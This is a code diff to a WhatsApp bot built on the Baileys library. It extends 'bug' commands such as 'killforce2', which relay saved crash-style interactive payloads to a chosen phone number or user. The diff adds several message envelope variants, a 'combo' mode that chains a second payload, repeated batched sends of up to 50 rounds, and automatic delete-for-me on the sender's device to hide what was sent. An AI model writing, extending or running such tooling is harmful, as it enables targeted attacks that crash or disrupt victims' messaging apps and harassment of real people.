@@ -9,6 +9,7 @@
  */
 
 const path = require('path');
+const crypto = require('crypto');
 const { jidNormalizedUser, generateWAMessageFromContent } = require('@whiskeysockets/baileys');
 const { blank, IosCrashParsing, iosinVisFC3, crashgrup } = require('../lib/famofc');
 const ownerManager = require('../utils/ownerManager');
@@ -53,6 +54,107 @@ const NATIVE_FLOW_ADDITIONAL_NODES = [
         ]
     }
 ];
+const CALL_PERMISSION_ADDITIONAL_NODES = [
+    {
+        tag: 'biz',
+        attrs: {},
+        content: [
+            {
+                tag: 'interactive',
+                attrs: { type: 'native_flow', v: '1' },
+                content: [{ tag: 'native_flow', attrs: { v: '2', name: 'call_permission_request' } }]
+            }
+        ]
+    }
+];
+
+function extractDeliveryMode(rawArgs = [], defaultMode = 'viewonce') {
+    const cleaned = [];
+    let mode = defaultMode;
+    for (const raw of rawArgs) {
+        const tok = String(raw || '').trim();
+        if (!tok) continue;
+        const low = tok.toLowerCase();
+        if (['v1', 'native', 'v2', 'v3', 'v4', 'viewonce', 'combo'].includes(low)) {
+            mode = (low === 'v1') ? 'native' : (low === 'v4' ? 'viewonce' : low);
+        } else {
+            cleaned.push(tok);
+        }
+    }
+    return { mode, cleanedArgs: cleaned };
+}
+
+function buildRelayEnvelope(interactiveMessage, mode, fallbackNodes) {
+    const buttonsList = interactiveMessage?.nativeFlowMessage?.buttons || [];
+    const bodyText = interactiveMessage?.body?.text ?? '';
+    const nativeInteractive = {
+        header: interactiveMessage?.header || { hasMediaAttachment: false },
+        body: { text: bodyText },
+        nativeFlowMessage: {
+            messageParamsJson: interactiveMessage?.nativeFlowMessage?.messageParamsJson || '{}',
+            buttons: buttonsList
+        }
+    };
+
+    if (mode === 'native') {
+        return {
+            msgToRelay: {
+                messageContextInfo: { messageSecret: crypto.randomBytes(32) },
+                interactiveMessage: nativeInteractive
+            },
+            additionalNodes: NATIVE_FLOW_ADDITIONAL_NODES,
+            allowQuoted: false
+        };
+    }
+    if (mode === 'v2') {
+        return {
+            msgToRelay: {
+                viewOnceMessage: {
+                    message: {
+                        messageContextInfo: {
+                            deviceListMetadata: {},
+                            deviceListMetadataVersion: 2,
+                            messageSecret: crypto.randomBytes(32)
+                        },
+                        interactiveMessage: nativeInteractive
+                    }
+                }
+            },
+            additionalNodes: CALL_PERMISSION_ADDITIONAL_NODES,
+            allowQuoted: false
+        };
+    }
+    if (mode === 'v3') {
+        return {
+            msgToRelay: {
+                messageContextInfo: {
+                    deviceListMetadata: {},
+                    deviceListMetadataVersion: 2,
+                    messageSecret: crypto.randomBytes(32)
+                },
+                interactiveMessage: nativeInteractive
+            },
+            additionalNodes: CALL_PERMISSION_ADDITIONAL_NODES,
+            allowQuoted: false
+        };
+    }
+    // Default 'viewonce' (exact .bugmini / .run path)
+    return {
+        msgToRelay: {
+            viewOnceMessage: {
+                message: {
+                    messageContextInfo: {
+                        deviceListMetadata: {},
+                        deviceListMetadataVersion: 2
+                    },
+                    interactiveMessage
+                }
+            }
+        },
+        additionalNodes: fallbackNodes,
+        allowQuoted: true
+    };
+}
 
 async function resolveTargetJid(jid, sock, msg) {
     if (!jid) return jid;
@@ -406,12 +508,15 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
         defaultCount = 5,
         maxCount = 10,
         batchSize = 0,
-        batchDelayMs = 0
+        batchDelayMs = 0,
+        defaultDeliveryMode = 'viewonce'
     } = options;
 
     if (!isOwner) {
         return await sock.sendMessage(from, { text: "❌ *Sirf Bot Owner is command ko use kar sakta hai!*" }, { quoted: msg });
     }
+
+    const { mode: deliveryMode, cleanedArgs } = extractDeliveryMode(args, defaultDeliveryMode);
 
     let payloadData;
     try {
@@ -426,7 +531,7 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
         return await sock.sendMessage(from, { text: `❌ *${label} payload invalid ya empty hai!*` }, { quoted: msg });
     }
 
-    const firstArg = String(args[0] || '').trim();
+    const firstArg = String(cleanedArgs[0] || '').trim();
     if (/^(help|info|usage|\?)$/i.test(firstArg)) {
         const delayLine = batchSize > 0 && batchDelayMs > 0
             ? `\n┃ ⏱️ *Cooldown:* Har ${batchSize} msgs ke baad ${(batchDelayMs / 1000).toFixed(0)}s delay`
@@ -445,6 +550,7 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
 ┃ • *${cmdExample} <number> <count>*
 ┃ • *${cmdExample} @user* / *${cmdExample} @user <count>*
 ┃ • Reply + *${cmdExample} inbox [count]*${delayLine}
+┃ • *Test Modes:* \`v1\` (native), \`v2\`, \`v3\`, \`v4\`, \`combo\`
 ┃
 ┃ 📖 Full Guide: *.bugmenu*
 ┃ ⚠️ *Access:* ${accessNote}
@@ -452,7 +558,7 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
         }, { quoted: msg });
     }
 
-    const resolved = await resolveRelayTargetAndCount(sock, from, msg, args, cmdExample, defaultCount, maxCount);
+    const resolved = await resolveRelayTargetAndCount(sock, from, msg, cleanedArgs, cmdExample, defaultCount, maxCount);
     if (resolved.error) {
         return await sock.sendMessage(from, { text: resolved.error }, { quoted: msg });
     }
@@ -478,9 +584,17 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
         } catch (_) {}
     }
 
-    const additionalNodes = Array.isArray(payloadData.additionalNodes) && payloadData.additionalNodes.length > 0
+    const fallbackNodes = Array.isArray(payloadData.additionalNodes) && payloadData.additionalNodes.length > 0
         ? payloadData.additionalNodes
         : NATIVE_FLOW_ADDITIONAL_NODES;
+
+    let safebugInteractive = null;
+    if (deliveryMode === 'combo') {
+        try {
+            delete require.cache[require.resolve(SAFEBUG_PAYLOAD_PATH)];
+            safebugInteractive = require(SAFEBUG_PAYLOAD_PATH)?.message?.interactiveMessage || null;
+        } catch (_) {}
+    }
 
     let normalizedUserJid;
     try {
@@ -490,13 +604,11 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
         normalizedUserJid = sock.user?.id || undefined;
     }
 
-    const preparedInteractive = interactiveMessage;
-
     await sock.sendMessage(from, { react: { text: reactEmoji, key: msg.key } }).catch(() => {});
 
-    if (count > 10) {
+    if (count > 10 || deliveryMode !== 'viewonce') {
         await sock.sendMessage(from, {
-            text: `⏳ *${label} Started*\n🎯 *Target:* \`${targetJid}\`\n📦 *Rounds:* ${count}x${batchSize > 0 ? ` (har ${batchSize} par ${(batchDelayMs / 1000).toFixed(0)}s delay)` : ''}`
+            text: `⏳ *${label} Started* [${deliveryMode}]\n🎯 *Target:* \`${targetJid}\`\n📦 *Rounds:* ${count}x${batchSize > 0 ? ` (har ${batchSize} par ${(batchDelayMs / 1000).toFixed(0)}s delay)` : ''}`
         }, { quoted: msg }).catch(() => {});
     }
 
@@ -506,65 +618,64 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
     let consecutiveFails = 0;
     let lastError = '';
 
+    const sendOneEnvelope = async (envelope) => {
+        const richMessage = generateWAMessageFromContent(targetJid, envelope.msgToRelay, {
+            userJid: normalizedUserJid,
+            ...(envelope.allowQuoted && targetJid === from && msg?.message ? { quoted: msg } : {})
+        });
+
+        if (richMessage?.key?.id && richMessage.message && globalThis.messageLogs && typeof globalThis.messageLogs === 'object') {
+            globalThis.messageLogs[richMessage.key.id] = {
+                rawMessage: richMessage.message,
+                text: '',
+                remoteJid: targetJid,
+                fromMe: true,
+                timestamp: Date.now()
+            };
+        }
+
+        await Promise.race([
+            sock.relayMessage(targetJid, richMessage.message, {
+                messageId: richMessage.key.id,
+                additionalNodes: envelope.additionalNodes
+            }),
+            new Promise((_, rej) => setTimeout(() => rej(new Error('Relay timeout (10s)')), 10000))
+        ]);
+
+        if (richMessage?.key?.id && typeof sock.chatModify === 'function') {
+            const sentTs = Number(richMessage.messageTimestamp || Math.floor(Date.now() / 1000));
+            const msgKey = {
+                id: richMessage.key.id,
+                remoteJid: targetJid,
+                fromMe: true
+            };
+            const cleanTask = (async () => {
+                await new Promise(r => setTimeout(r, 300));
+                await sock.chatModify(
+                    { deleteForMe: { deleteMedia: true, key: msgKey, timestamp: sentTs } },
+                    targetJid
+                ).catch(() => {});
+            })();
+            cleanupPending.push(cleanTask);
+            if (cleanupPending.length > 50) cleanupPending.shift();
+        }
+    };
+
     try {
         for (let i = 0; i < count; i++) {
             try {
-                const msgToRelay = {
-                    viewOnceMessage: {
-                        message: {
-                            messageContextInfo: {
-                                deviceListMetadata: {},
-                                deviceListMetadataVersion: 2
-                            },
-                            interactiveMessage: preparedInteractive
-                        }
+                if (deliveryMode === 'combo') {
+                    if (i === 0 && safebugInteractive) {
+                        await sendOneEnvelope(buildRelayEnvelope(safebugInteractive, 'viewonce', NATIVE_FLOW_ADDITIONAL_NODES));
+                        await new Promise(r => setTimeout(r, 200));
                     }
-                };
-
-                const richMessage = generateWAMessageFromContent(targetJid, msgToRelay, {
-                    userJid: normalizedUserJid,
-                    ...(targetJid === from && msg?.message ? { quoted: msg } : {})
-                });
-
-                if (richMessage?.key?.id && richMessage.message && globalThis.messageLogs && typeof globalThis.messageLogs === 'object') {
-                    globalThis.messageLogs[richMessage.key.id] = {
-                        rawMessage: richMessage.message,
-                        text: '',
-                        remoteJid: targetJid,
-                        fromMe: true,
-                        timestamp: Date.now()
-                    };
+                    await sendOneEnvelope(buildRelayEnvelope(interactiveMessage, 'native', fallbackNodes));
+                } else {
+                    await sendOneEnvelope(buildRelayEnvelope(interactiveMessage, deliveryMode, fallbackNodes));
                 }
-
-                await Promise.race([
-                    sock.relayMessage(targetJid, richMessage.message, {
-                        messageId: richMessage.key.id,
-                        additionalNodes
-                    }),
-                    new Promise((_, rej) => setTimeout(() => rej(new Error('Relay timeout (10s)')), 10000))
-                ]);
 
                 sentCount++;
                 consecutiveFails = 0;
-
-                // Auto Delete-For-Me on sender/owner device (non-blocking so batch timing stays accurate)
-                if (richMessage?.key?.id && typeof sock.chatModify === 'function') {
-                    const sentTs = Number(richMessage.messageTimestamp || Math.floor(Date.now() / 1000));
-                    const msgKey = {
-                        id: richMessage.key.id,
-                        remoteJid: targetJid,
-                        fromMe: true
-                    };
-                    const cleanTask = (async () => {
-                        await new Promise(r => setTimeout(r, 300));
-                        await sock.chatModify(
-                            { deleteForMe: { deleteMedia: true, key: msgKey, timestamp: sentTs } },
-                            targetJid
-                        ).catch(() => {});
-                    })();
-                    cleanupPending.push(cleanTask);
-                    if (cleanupPending.length > 50) cleanupPending.shift();
-                }
             } catch (relayErr) {
                 failCount++;
                 consecutiveFails++;
@@ -626,7 +737,8 @@ async function killforce2Command(sock, from, msg, isOwner, args = []) {
         defaultCount: 50,
         maxCount: 50,
         batchSize: 10,
-        batchDelayMs: 2000
+        batchDelayMs: 2000,
+        defaultDeliveryMode: 'native'
     });
 }
 
